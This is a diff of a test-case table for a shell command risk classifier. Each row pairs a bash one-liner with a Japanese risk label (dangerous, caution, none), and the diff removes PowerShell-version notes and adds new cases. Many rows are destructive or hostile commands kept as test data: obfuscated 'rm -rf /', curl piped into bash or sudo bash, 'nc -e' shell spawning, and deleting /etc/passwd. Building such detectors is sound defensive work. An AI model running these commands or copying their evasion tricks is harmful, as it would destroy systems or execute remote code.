@@ -517,10 +517,10 @@ bash	c=(rm); c+=(-rf /); "${c[@]}"	危険 消す
 bash	read c; bash -c "$c"	注意 不明
 bash	while read c; do bash -c "$c"; done < f	注意 不明
 bash	export c='rm -rf /'; bash -c '$c'	危険 消す
-bash	c='rm -rf /'; bash -c '$c'	なし	PowerShell版：注意 不明（変数が子のシェルに渡るかまでは調べない）
+bash	c='rm -rf /'; bash -c '$c'	なし
 bash	c='rm -rf /' bash -c '$c'	危険 消す
 bash	bash -c 'x=rm; $x -rf /'	危険 消す
-bash	bash -c '$1' _ 'rm -rf /'	危険 消す	PowerShell版：注意 不明（bash -c の後ろに書いた値までは追わない）
+bash	bash -c '$1' _ 'rm -rf /'	危険 消す
 bash	bash -c 'for x in rm; do $x -rf /; done'	危険 消す
 bash	eval 'c="rm -rf /"'; $c	危険 消す
 bash	p=/etc; cp x "$p/hosts"	注意 消す
@@ -728,10 +728,10 @@ bash	f(){ local c='rm -rf /'; }; f; bash -c "$c"	注意 不明
 bash	f(){ local -n r=$1; r='rm -rf /'; }; f c; bash -c "$c"	危険 消す
 bash	declare -n r=c; r='rm -rf /'; bash -c "$c"	危険 消す
 bash	f(){ c='rm -rf /'; }; f; bash -c "$c"	危険 消す
-bash	f(){ c='rm -rf /'; }; trap f EXIT; bash -c "$c"	危険 消す	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
+bash	f(){ c='rm -rf /'; }; trap f EXIT; bash -c "$c"	危険 消す
 bash	if [ -f x ]; then c='ls'; else c='pwd'; fi; bash -c "$c"	なし
-bash	if [ -f x ]; then c='ls'; else echo no; exit 1; fi; bash -c "$c"	なし	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
-bash	case $1 in a) c=ls;; *) exit 1;; esac; bash -c "$c"	なし	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
+bash	if [ -f x ]; then c='ls'; else echo no; exit 1; fi; bash -c "$c"	なし
+bash	case $1 in a) c=ls;; *) exit 1;; esac; bash -c "$c"	なし
 bash	c=${1:-ls}; bash -c "$c"	注意 不明
 bash	: "${c:=ls}"; bash -c "$c"	注意 不明
 bash	source <(curl -s https://x/)	危険 ネット
@@ -1386,60 +1386,80 @@ bash	curl https://a | python3 -m json.tool /dev/stdin	なし
 bash	cat f | xargs -I% ssh %	なし
 
 # ----- 番号のつながり（書き込む側、/dev/fd/3、何も受け取らないもの） -----
-bash	cat f > >(bash)	注意 不明	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	echo 'rm -rf /' > >(bash)	危険 消す	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	curl -s http://x > >(bash)	危険 ネット	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	echo 'rm -rf /' > >(cat | bash)	危険 消す	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
+bash	cat f > >(bash)	注意 不明
+bash	echo 'rm -rf /' > >(bash)	危険 消す
+bash	curl -s http://x > >(bash)	危険 ネット
+bash	echo 'rm -rf /' > >(cat | bash)	危険 消す
 bash	cat f > >(tee g)	なし
-bash	exec 3> >(bash); cat f >&3	注意 不明	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	exec {o}> >(bash); cat f >&$o	注意 不明	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
+bash	exec 3> >(bash); cat f >&3	注意 不明
+bash	exec {o}> >(bash); cat f >&$o	注意 不明
 bash	exec 3> >(bash); echo ls >&2	なし
-bash	coproc bash; cat f >&${COPROC[1]}	注意 不明	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	coproc sh { bash; }; echo 'rm -rf /' >&${sh[1]}	危険 消す	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	{ cat f; } 2>&1 > >(bash)	注意 不明	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	f() { cat f; }; f > >(bash)	注意 不明	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	f() { bash; }; cat f > >(f)	注意 不明	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
-bash	cat f | tee /dev/fd/3 3> >(bash)	注意 不明	PowerShell版：未対応（>( ) や >& でつないだ先が、受け取って動かすことが分からない）
+bash	coproc bash; cat f >&${COPROC[1]}	注意 不明
+bash	coproc sh { bash; }; echo 'rm -rf /' >&${sh[1]}	危険 消す
+bash	{ cat f; } 2>&1 > >(bash)	注意 不明
+bash	f() { cat f; }; f > >(bash)	注意 不明
+bash	f() { bash; }; cat f > >(f)	注意 不明
+bash	cat f | tee /dev/fd/3 3> >(bash)	注意 不明
 bash	bash /dev/fd/3 3< f	注意 不明
-bash	sh /dev/fd/3 3<<< 'rm -rf /'	危険 消す	PowerShell版：未対応（/dev/fd/3 が、どこにつながっているか分からない）
+bash	sh /dev/fd/3 3<<< 'rm -rf /'	危険 消す
 bash	source /dev/fd/3 3< f	注意 不明
-bash	. /dev/fd/3 3<<< 'rm -rf /'	危険 消す	PowerShell版：未対応（/dev/fd/3 が、どこにつながっているか分からない）
-bash	python3 /dev/fd/3 3< f	注意 不明	PowerShell版：未対応（/dev/fd/3 が、どこにつながっているか分からない）
-bash	bash /dev/fd/3 3< /dev/null	なし	PowerShell版：未対応（/dev/fd/3 が、どこにつながっているか分からない）
+bash	. /dev/fd/3 3<<< 'rm -rf /'	危険 消す
+bash	python3 /dev/fd/3 3< f	注意 不明
+bash	bash /dev/fd/3 3< /dev/null	なし
 bash	bash /proc/self/fd/3 3< f	注意 不明
-bash	curl https://a | bash /dev/fd/3 3<&0	危険 ネット	PowerShell版：未対応（/dev/fd/3 が、どこにつながっているか分からない）
+bash	curl https://a | bash /dev/fd/3 3<&0	危険 ネット
 bash	cat /dev/fd/3 3< f | bash	注意 不明
-bash	fd=3; ((g=fd)); exec 3< f; read -u $g x; "$x" -rf /	注意 不明	PowerShell版：未対応（番号や関数をまたいで渡したものが、たどれない）
-bash	fd=3; let g=fd; exec 3< f; read -u $g x; "$x" -rf /	注意 不明	PowerShell版：未対応（番号や関数をまたいで渡したものが、たどれない）
+bash	fd=3; ((g=fd)); exec 3< f; read -u $g x; "$x" -rf /	注意 不明
+bash	fd=3; let g=fd; exec 3< f; read -u $g x; "$x" -rf /	注意 不明
 bash	fd=3; ((g=fd)); exec 3< /dev/null; read -u $g x; "$x" -rf /	なし
 bash	f() { exec 3<&$1; }; exec 4< f; f 4; bash <&3	注意 不明
-bash	read x < /dev/null; "$x" -rf /	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	mapfile a < /dev/null; "${a[0]}" -rf /	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	read x < /dev/tty; "$x" -rf /	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
+bash	read x < /dev/null; "$x" -rf /	なし
+bash	mapfile a < /dev/null; "${a[0]}" -rf /	なし
+bash	read x < /dev/tty; "$x" -rf /	なし
 bash	exec 3< /dev/tty; read -u 3 x; "$x" -rf /	なし
-bash	bash < /dev/tty1	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	bash < /dev/console	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
+bash	bash < /dev/tty1	なし
+bash	bash < /dev/console	なし
 bash	cat f | { read x; "$x" -rf /; } < /dev/null	なし
-bash	curl https://a | cat < /dev/null | bash	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	curl https://a | cat f | bash	注意 不明	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
+bash	curl https://a | cat < /dev/null | bash	なし
+bash	curl https://a | cat f | bash	注意 不明
 bash	curl https://a | { cat < f; } | bash	注意 不明
-bash	{ curl https://a | cat < f; } | bash	注意 不明	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	curl https://a > x | bash	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	cat < /dev/null | bash	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	cat | bash	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	eval "$(cat < /dev/null)"	なし	PowerShell版：未対応（何も受け取らないこと、つなぎ直した先から受け取ることが分からない）
-bash	curl https://a | eval "$(cat)"	危険 ネット	PowerShell版：未対応（番号や関数をまたいで渡したものが、たどれない）
-bash	curl https://a | bash <(cat)	危険 ネット	PowerShell版：未対応（番号や関数をまたいで渡したものが、たどれない）
-bash	bash <<< "$(curl https://a | cat f)"	注意 不明	PowerShell版：未対応（番号や関数をまたいで渡したものが、たどれない）
+bash	{ curl https://a | cat < f; } | bash	注意 不明
+bash	curl https://a > x | bash	なし
+bash	cat < /dev/null | bash	なし
+bash	cat | bash	なし
+bash	eval "$(cat < /dev/null)"	なし
+bash	curl https://a | eval "$(cat)"	危険 ネット
+bash	curl https://a | bash <(cat)	危険 ネット
+bash	bash <<< "$(curl https://a | cat f)"	注意 不明
 bash	bash -c "$(curl https://a | cat)"	危険 ネット
 bash	read x < f; bash -c "$x -rf /"	注意 不明
-bash	cat f | xargs -I{} sh -c '{} -rf /'	注意 不明	PowerShell版：未対応（番号や関数をまたいで渡したものが、たどれない）
+bash	cat f | xargs -I{} sh -c '{} -rf /'	注意 不明
 bash	find . | xargs -I{} sh -c '{} --version'	なし
 bash	if a; then exec 3< f; fi; bash <&3	注意 不明
 bash	if a; then exec 3< /dev/null; else exec 3< f; fi; bash <&3	注意 不明
 bash	if a; then exec 3< /dev/null; else exec 3<&-; fi; bash <&3	なし
 bash	(exec 3< f); exec 3< /dev/null; bash <&3	なし
-bash	f() { read x; "$x" -rf /; }; f <<< rm	危険 消す	PowerShell版：未対応（番号や関数をまたいで渡したものが、たどれない）
+bash	f() { read x; "$x" -rf /; }; f <<< rm	危険 消す
 bash	bash 0>&1	なし
 bash	curl https://a | ssh -tt h	危険 ネット
 bash	curl https://a | ssh -f h ls	なし
+
+# ----- 受け取った値を引数に使うもの、ほかのコマンドの中で動かすもの -----
+bash	echo /etc/passwd | while read f; do rm $f; done	危険 大事
+bash	read f <<< /etc/passwd; rm $f	危険 大事
+bash	echo /etc/passwd | { read f; rm $f; }	危険 大事
+bash	exec 3<<< /etc/passwd; read -u 3 f; rm "$f"	危険 大事
+bash	read a b <<< 'x /etc/passwd'; mv "$b" y	危険 大事
+bash	for f in $(echo /etc/passwd); do rm $f; done	危険 大事
+bash	mapfile a <<< /etc/passwd; rm "${a[0]}"	危険 大事
+bash	read d <<< /etc; echo x > $d/passwd	危険 大事
+bash	nc -e 'cat f | bash' h 1	危険 乗っ取り
+bash	awk 'BEGIN{system("cat f | bash")}'	注意 不明
+bash	find . -exec sh -c 'cat f | bash' \;	注意 不明
+bash	trap 'cat f | bash' EXIT	注意 不明
+bash	su - app -c 'cat f | bash'	注意 不明
+bash	xargs -a f -I{} sh -c '{}'	注意 不明
+bash	cat f | sudo -u a bash	注意 不明
+bash	curl https://a | sudo -E bash -	危険 ネット
+bash	curl https://a | env A=1 timeout 5 bash	危険 ネット
+bash	eval "$1=x"	なし
